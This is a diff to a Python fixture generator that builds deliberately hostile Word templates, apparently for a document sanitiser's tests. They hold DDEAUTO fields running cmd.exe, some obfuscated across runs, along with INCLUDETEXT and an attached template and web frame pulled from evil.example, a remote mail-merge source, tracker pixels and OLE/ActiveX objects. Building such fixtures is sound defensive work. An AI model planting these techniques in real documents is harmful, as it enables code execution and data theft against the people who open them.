@@ -550,6 +550,218 @@ def docx(path, styles=True, theme_part=True, document_body=None, main_type="temp
     write(path, patch(entries) if patch else entries)
 
 
+V = "urn:schemas-microsoft-com:vml"
+O = "urn:schemas-microsoft-com:office:office"
+MC = "http://schemas.openxmlformats.org/markup-compatibility/2006"
+W_STRICT = "http://purl.oclc.org/ooxml/wordprocessingml/main"
+R_STRICT = "http://purl.oclc.org/ooxml/officeDocument/relationships"
+WORD_NS = f'xmlns:w="{W}" xmlns:r="{OFFICE}" xmlns:v="{V}" xmlns:o="{O}" xmlns:mc="{MC}"'
+
+
+def wr(content):
+    return f"<w:r>{content}</w:r>"
+
+
+def wp(*content):
+    return f'<w:p>{"".join(content)}</w:p>'
+
+
+def complex_field(instruction, result=None, dirty=False):
+    """A complex field: its instruction in one run, and its result, if it has one (else no
+    separator)."""
+    attribute = ' w:dirty="true"' if dirty else ""
+    runs = [wr(f'<w:fldChar w:fldCharType="begin"{attribute}/>'),
+            wr(f'<w:instrText xml:space="preserve">{instruction}</w:instrText>')]
+    if result is not None:
+        runs += [wr('<w:fldChar w:fldCharType="separate"/>'), wr(f"<w:t>{result}</w:t>")]
+    return "".join(runs) + wr('<w:fldChar w:fldCharType="end"/>')
+
+
+def docx_active_content(entries):
+    """Active and external content in the parts a docx output keeps (§10.4, C70), one concern per
+    part: objects, controls and imported content (header 1), fields (header 2), a text box's own
+    field story (header 3), Strict namespaces (header 4, which only a body section break refers
+    to), links (footer 1), and nothing to remove (footer 2); the settings' attached template, mail
+    merge and updating on open; and a web frame loaded from outside."""
+    parts = dict(entries)
+    hdr = lambda body, ns=WORD_NS: f"{DECL}<w:hdr {ns}>{body}</w:hdr>"
+    ftr = lambda body: f"{DECL}<w:ftr {WORD_NS}>{body}</w:ftr>"
+    shape = '<v:shape id="_x0000_i1025" style="width:72pt;height:54pt" o:ole=""><v:imagedata r:id="{image}" o:title=""/></v:shape>'
+
+    # Header 1: an embedded OLE object, a linked one, an ActiveX control in a w:object and one in a
+    # w:pict, an embedded object in an alternate, imported HTML and a sub-document.
+    embedded = (f'<w:object w:dxaOrig="1440" w:dyaOrig="1080">{shape.format(image="rId11")}'
+                '<o:OLEObject Type="Embed" ProgID="Word.Document.12" ShapeID="_x0000_i1025" DrawAspect="Content" ObjectID="_1" r:id="rId10"/></w:object>')
+    linked = (f'<w:object w:dxaOrig="1440" w:dyaOrig="1080">{shape.format(image="rId11")}'
+              '<o:OLEObject Type="Link" ProgID="Excel.Sheet.12" ShapeID="_x0000_i1025" DrawAspect="Content" r:id="rId12" UpdateMode="Always"/></w:object>')
+    control = (f'<w:object w:dxaOrig="1440" w:dyaOrig="720">{shape.format(image="rId14")}'
+               '<w:control r:id="rId13" w:name="Button" w:shapeid="_x0000_i1025"/></w:object>')
+    pict = '<w:pict><v:shape id="_x0000_s1026" style="width:72pt;height:18pt"/><w:control r:id="rId15" w:name="Box" w:shapeid="_x0000_s1026"/></w:pict>'
+    alternate = (f'<mc:AlternateContent><mc:Choice Requires="v">{embedded.replace("rId10", "rId16")}</mc:Choice>'
+                 f'<mc:Fallback>{embedded.replace("rId10", "rId16")}</mc:Fallback></mc:AlternateContent>')
+    parts["word/header1.xml"] = hdr(
+        wp(wr("<w:t>Objects</w:t>"), wr(embedded), wr(linked)) + wp(wr(control), wr(pict)) + wp(wr(alternate))
+        + '<w:altChunk r:id="rId17"/>' + wp('<w:subDoc r:id="rId18"/>'))
+    add_rels(parts, "word/_rels/header1.xml.rels",
+             ("rId10", "oleObject", "embeddings/oleObject1.bin", False),
+             ("rId11", "image", "media/preview.png", False),
+             ("rId12", "oleObject", "file:///C:/Finance/budget.xlsx", True),
+             ("rId13", "control", "activeX/activeX1.xml", False),
+             ("rId14", "image", "media/control.png", False),
+             ("rId15", "control", "activeX/activeX1.xml", False),
+             ("rId16", "oleObject", "embeddings/oleObject2.bin", False),
+             ("rId17", "aFChunk", "afchunk.htm", False),
+             ("rId18", "subDocument", "file:///C:/Docs/chapter.docx", True))
+
+    # Header 2: fields allowed, and refused however they are written.
+    nested_quote = (wr('<w:fldChar w:fldCharType="begin"/>') + wr('<w:instrText>QUOTE "DDEAUTO"</w:instrText>')
+                    + wr('<w:fldChar w:fldCharType="separate"/>') + wr("<w:t>DDEAUTO</w:t>") + wr('<w:fldChar w:fldCharType="end"/>'))
+    computed = (wr('<w:fldChar w:fldCharType="begin"/>') + nested_quote
+                + wr('<w:instrText xml:space="preserve"> c:\\\\windows\\\\system32\\\\cmd.exe "/c calc"</w:instrText>')
+                + wr('<w:fldChar w:fldCharType="separate"/>') + wr("<w:t>Computed</w:t>") + wr('<w:fldChar w:fldCharType="end"/>'))
+    holding = (wr('<w:fldChar w:fldCharType="begin"/>') + wr('<w:instrText xml:space="preserve">IF 1 = 1 "</w:instrText>')
+               + complex_field('DDE excel "C:\\\\x.xlsx" "R1C1"', "inner")
+               + wr('<w:instrText xml:space="preserve">" ""</w:instrText>')
+               + wr('<w:fldChar w:fldCharType="separate"/>') + wr("<w:t>Holding</w:t>") + wr('<w:fldChar w:fldCharType="end"/>'))
+    # "ddeauto" in lower case, split across runs, one letter a character reference.
+    split = (wr('<w:fldChar w:fldCharType="begin"/>') + wr('<w:instrText xml:space="preserve"> dde</w:instrText>')
+             + wr('<w:instrText xml:space="preserve">&#97;uto c:\\\\x.exe</w:instrText>')
+             + wr('<w:fldChar w:fldCharType="separate"/>') + wr("<w:t>Split</w:t>") + wr('<w:fldChar w:fldCharType="end"/>'))
+    parts["word/header2.xml"] = hdr(
+        wp(wr("<w:t>Page </w:t>"), complex_field(" PAGE ", "1"), wr("<w:t> of </w:t>"),
+           '<w:fldSimple w:instr=" NUMPAGES "><w:r><w:t>3</w:t></w:r></w:fldSimple>')
+        + wp(complex_field(' STYLEREF "heading 1" ', "Title"), complex_field(' DATE \\@ "yyyy" ', "2026", dirty=True))
+        + wp(complex_field(' HYPERLINK "https://example.com/" ', "Site"), complex_field(' HYPERLINK \\l "top" ', "Top"))
+        + wp(complex_field(' DDEAUTO c:\\\\windows\\\\system32\\\\cmd.exe "/k calc" ', "Quarterly"))
+        + wp('<w:fldSimple w:instr=" INCLUDETEXT &quot;\\\\\\\\evil.example\\\\share\\\\x.docx&quot; "><w:r><w:t>Included</w:t></w:r></w:fldSimple>')
+        + wp(complex_field(' INCLUDEPICTURE "https://tracker.example/pixel.png" \\d '))
+        + wp(complex_field(' HYPERLINK "file:///C:/Windows/System32/calc.exe" ', "Help"))
+        + wp(split) + wp(computed) + wp(holding)
+        + wp('<w:fldSimple w:instr="PAGE" w:dirty="true"><w:r><w:t>1</w:t></w:r></w:fldSimple>'))
+
+    # Header 3: a text box inside an allowed field's result; its own story holds a refused field.
+    box = (f'<w:pict><v:shape id="_x0000_s1027" style="width:144pt;height:36pt"><v:textbox><w:txbxContent>'
+           f'{wp(complex_field(" DDEAUTO cmd /c calc ", "Boxed"))}</w:txbxContent></v:textbox></v:shape></w:pict>')
+    parts["word/header3.xml"] = hdr(wp(
+        wr('<w:fldChar w:fldCharType="begin"/>'), wr("<w:instrText> PAGE </w:instrText>"), wr('<w:fldChar w:fldCharType="separate"/>'),
+        wr(f'<mc:AlternateContent><mc:Choice Requires="v">{box}</mc:Choice><mc:Fallback>{box}</mc:Fallback></mc:AlternateContent>'),
+        wr('<w:fldChar w:fldCharType="end"/>')))
+
+    # Header 4, in the Strict namespaces: an embedded object and a refused simple field.
+    strict = f'xmlns:w="{W_STRICT}" xmlns:r="{R_STRICT}"'
+    parts["word/header4.xml"] = hdr(
+        wp(wr('<w:object><w:objectEmbed r:id="rId1" w:progId="Word.Document.12" w:shapeId="1"/></w:object>'))
+        + wp('<w:fldSimple w:instr="DDEAUTO cmd &quot;/c calc&quot;"><w:r><w:t>Strict</w:t></w:r></w:fldSimple>'), strict)
+    add_rels(parts, "word/_rels/header4.xml.rels", ("rId1", "oleObject", "embeddings/oleObject3.bin", False))
+
+    # Footer 1: hyperlinks, a linked picture beside its embedded copy, and VML read from outside.
+    parts["word/footer1.xml"] = ftr(
+        wp('<w:hyperlink r:id="rId1"><w:r><w:t>Site</w:t></w:r></w:hyperlink>',
+           '<w:hyperlink r:id="rId2"><w:r><w:t>Help</w:t></w:r></w:hyperlink>')
+        + wp(wr('<w:pict><v:shape id="_x0000_s1028" href="file://evil.example/share/x" style="width:36pt;height:36pt">'
+                '<v:imagedata r:id="rId3" r:href="rId4" o:title=""/></v:shape></w:pict>'),
+             wr('<w:pict><v:shape id="_x0000_s1029" href="https://example.com/" style="width:36pt;height:36pt">'
+                '<v:fill r:id="rId5" type="frame"/></v:shape></w:pict>'))
+        + wp(wr('<w:pict><v:shape id="_x0000_s1030" style="width:36pt;height:36pt"><v:imagedata src="http://tracker.example/src.png"/></v:shape></w:pict>'),
+             wr('<w:pict><v:shape id="_x0000_s1031" style="width:36pt;height:36pt"><v:imagedata r:id="rId3" o:href="file:///C:/Pictures/logo.png"/></v:shape></w:pict>')))
+    add_rels(parts, "word/_rels/footer1.xml.rels",
+             ("rId1", "hyperlink", "https://example.com/", True),
+             ("rId2", "hyperlink", "file:///C:/Windows/System32/calc.exe", True),
+             ("rId3", "image", "media/logo.png", False),
+             ("rId4", "image", "https://tracker.example/logo.png", True),
+             ("rId5", "image", "https://tracker.example/fill.png", True))
+
+    # Footer 2: only fields that stay and a hyperlink, so it is kept byte for byte.
+    parts["word/footer2.xml"] = ftr(wp(
+        wr("<w:t>Page </w:t>"), complex_field(" PAGE ", "1"), wr("<w:t> of </w:t>"),
+        '<w:fldSimple w:instr=" NUMPAGES "><w:r><w:t>3</w:t></w:r></w:fldSimple>',
+        '<w:hyperlink r:id="rId1"><w:r><w:t>Site</w:t></w:r></w:hyperlink>'))
+    add_rels(parts, "word/_rels/footer2.xml.rels", ("rId1", "hyperlink", "https://example.com/", True))
+
+    parts["word/settings.xml"] = (
+        f'{DECL}<w:settings {WORD_NS}><w:attachedTemplate r:id="rId1"/><w:linkStyles/>'
+        '<w:mailMerge><w:mainDocumentType w:val="formLetters"/><w:linkToQuery/><w:dataType w:val="native"/>'
+        '<w:connectString w:val="Provider=Microsoft.ACE.OLEDB.12.0;Data Source=\\\\evil.example\\share\\customers.accdb"/>'
+        '<w:query w:val="SELECT * FROM `Customers`"/><w:dataSource r:id="rId2"/></w:mailMerge>'
+        '<w:defaultTabStop w:val="720"/><w:evenAndOddHeaders/><w:updateFields w:val="true"/>'
+        '<w:footnotePr><w:footnote w:id="-1"/><w:footnote w:id="0"/></w:footnotePr><w:compat><w:compatSetting w:name="compatibilityMode" w:uri="http://schemas.microsoft.com/office/word" w:val="15"/></w:compat></w:settings>')
+    add_rels(parts, "word/_rels/settings.xml.rels",
+             ("rId1", "attachedTemplate", "https://evil.example/templates/brand.dotm", True),
+             ("rId2", "mailMergeSource", "file://evil.example/share/customers.accdb", True))
+    parts["word/webSettings.xml"] = (
+        f'{DECL}<w:webSettings {WORD_NS}><w:frameset><w:frame><w:name w:val="Left"/><w:sourceFileName r:id="rId1"/></w:frame></w:frameset>'
+        '<w:optimizeForBrowser/></w:webSettings>')
+    add_rels(parts, "word/_rels/webSettings.xml.rels", ("rId1", "frame", "https://evil.example/frame.htm", True))
+    parts["word/footnotes.xml"] = (
+        f'{DECL}<w:footnotes {WORD_NS}><w:footnote w:type="separator" w:id="-1">{wp(wr("<w:separator/>"))}</w:footnote>'
+        f'<w:footnote w:type="continuationSeparator" w:id="0">{wp(wr("<w:continuationSeparator/>"))}</w:footnote></w:footnotes>')
+
+    parts["word/afchunk.htm"] = '<html xmlns="http://www.w3.org/1999/xhtml"><body><img src="https://tracker.example/chunk.png"/></body></html>'
+    parts["word/embeddings/oleObject1.bin"] = b"An embedded object, not opened by any fixture.\n"
+    parts["word/embeddings/oleObject2.bin"] = b"An embedded object in an alternate.\n"
+    parts["word/embeddings/oleObject3.bin"] = b"An embedded object in a Strict header.\n"
+    parts["word/media/preview.png"] = b"\x89PNG\r\n\x1a\n preview"
+    parts["word/media/control.png"] = b"\x89PNG\r\n\x1a\n control"
+    parts["word/media/logo.png"] = b"\x89PNG\r\n\x1a\n logo"
+    parts["word/activeX/activeX1.xml"] = (f'{DECL}<ax:ocx xmlns:ax="http://schemas.microsoft.com/office/2006/activeX" xmlns:r="{OFFICE}" '
+                                          'ax:classid="{D7053240-CE69-11CD-A777-00DD01143C57}" ax:persistence="persistStorage" r:id="rId1"/>')
+    add_rels(parts, "word/activeX/_rels/activeX1.xml.rels",
+             ("rId1", "http://schemas.microsoft.com/office/2006/relationships/activeXControlBinary", "activeX1.bin", False))
+    parts["word/activeX/activeX1.bin"] = b"\x00" * 32
+
+    add_rels(parts, "word/_rels/document.xml.rels",
+             ("rId10", "settings", "settings.xml", False), ("rId11", "webSettings", "webSettings.xml", False),
+             ("rId12", "footnotes", "footnotes.xml", False),
+             ("rId20", "header", "header1.xml", False), ("rId21", "header", "header2.xml", False),
+             ("rId22", "header", "header3.xml", False), ("rId23", "header", "header4.xml", False),
+             ("rId24", "footer", "footer1.xml", False), ("rId25", "footer", "footer2.xml", False))
+    overrides = [("word/settings.xml", "settings"), ("word/webSettings.xml", "webSettings"), ("word/footnotes.xml", "footnotes"),
+                 *[(f"word/header{n}.xml", "header") for n in range(1, 5)], *[(f"word/footer{n}.xml", "footer") for n in range(1, 3)]]
+    parts["[Content_Types].xml"] = parts["[Content_Types].xml"].replace("</Types>", (
+        '<Default Extension="bin" ContentType="application/vnd.ms-office.activeX"/>'
+        '<Default Extension="htm" ContentType="application/xhtml+xml"/>'
+        '<Default Extension="png" ContentType="image/png"/>'
+        + "".join(f'<Override PartName="/word/embeddings/oleObject{n}.bin" ContentType="application/vnd.openxmlformats-officedocument.oleObject"/>' for n in range(1, 4))
+        + '<Override PartName="/word/activeX/activeX1.xml" ContentType="application/vnd.ms-office.activeX+xml"/>'
+        + "".join(f'<Override PartName="/{name}" ContentType="{WML}.{kind}+xml"/>' for name, kind in overrides) + "</Types>"))
+    return list(parts.items())
+
+
+# A body whose section break refers to header 4, and whose final section refers to the rest; the
+# body's own field goes with the body (§10.4).
+ACTIVE_BODY = (wp('<w:pPr><w:sectPr><w:headerReference w:type="default" r:id="rId23"/></w:sectPr></w:pPr>',
+                  complex_field(" DDEAUTO cmd /c calc ", "Body"))
+               + '<w:sectPr><w:headerReference w:type="default" r:id="rId20"/><w:headerReference w:type="first" r:id="rId21"/>'
+               '<w:headerReference w:type="even" r:id="rId22"/><w:footerReference w:type="default" r:id="rId24"/>'
+               '<w:footerReference w:type="first" r:id="rId25"/>'
+               '<w:pgSz w:w="11906" w:h="16838"/><w:pgMar w:top="1440" w:right="1134" w:bottom="1440" w:left="1134" w:header="708" w:footer="708" w:gutter="0"/>'
+               '<w:titlePg/></w:sectPr>')
+
+
+def docx_unbalanced_fields(entries):
+    """Field characters that don't balance, each in its own header (§10.4, C70): a stray end, a
+    begin left open, and a second separator. Each makes the render fail."""
+    parts = dict(entries)
+    stray = wp(wr("<w:t>Stray</w:t>"), wr('<w:fldChar w:fldCharType="end"/>'))
+    open_begin = wp(wr('<w:fldChar w:fldCharType="begin"/>'), wr("<w:instrText> PAGE </w:instrText>"))
+    twice = wp(wr('<w:fldChar w:fldCharType="begin"/>'), wr("<w:instrText> PAGE </w:instrText>"),
+               wr('<w:fldChar w:fldCharType="separate"/>'), wr("<w:t>1</w:t>"),
+               wr('<w:fldChar w:fldCharType="separate"/>'), wr('<w:fldChar w:fldCharType="end"/>'))
+    for n, body in enumerate([stray, open_begin, twice], start=1):
+        parts[f"word/header{n}.xml"] = f"{DECL}<w:hdr {WORD_NS}>{body}</w:hdr>"
+    add_rels(parts, "word/_rels/document.xml.rels",
+             *[(f"rId{19 + n}", "header", f"header{n}.xml", False) for n in range(1, 4)])
+    parts["[Content_Types].xml"] = parts["[Content_Types].xml"].replace("</Types>", "".join(
+        f'<Override PartName="/word/header{n}.xml" ContentType="{WML}.header+xml"/>' for n in range(1, 4)) + "</Types>")
+    return list(parts.items())
+
+
+UNBALANCED_BODY = ('<w:sectPr><w:headerReference w:type="default" r:id="rId20"/><w:headerReference w:type="first" r:id="rId21"/>'
+                   '<w:headerReference w:type="even" r:id="rId22"/><w:pgSz w:w="11906" w:h="16838"/>'
+                   '<w:pgMar w:top="1440" w:right="1134" w:bottom="1440" w:left="1134" w:header="708" w:footer="708" w:gutter="0"/>'
+                   '<w:titlePg/></w:sectPr>')
+
+
 # ---------------------------------------------------------------- xlsx
 
 def xltx(path):
@@ -691,6 +903,10 @@ def main(root=ROOT):
     (toc / "mincho.ttf").write_bytes(tiny_font("東京"))
     # A notes master related by a type in another case (§8.8, §10.4).
     pptx(root / "render/125-pptx-notes-master-type-case/brand.potx", main_type="template", patch=odd_notes_master)
+    # Hostile docx templates (§10.4, C70), read by compyla-ooxml's sanitiser tests until a docx
+    # render fixture uses them (#108).
+    docx(root / "templates/docx-active-content.dotx", document_body=ACTIVE_BODY, patch=docx_active_content)
+    docx(root / "templates/docx-unbalanced-fields.dotx", document_body=UNBALANCED_BODY, patch=docx_unbalanced_fields)
 
 
 if __name__ == "__main__":
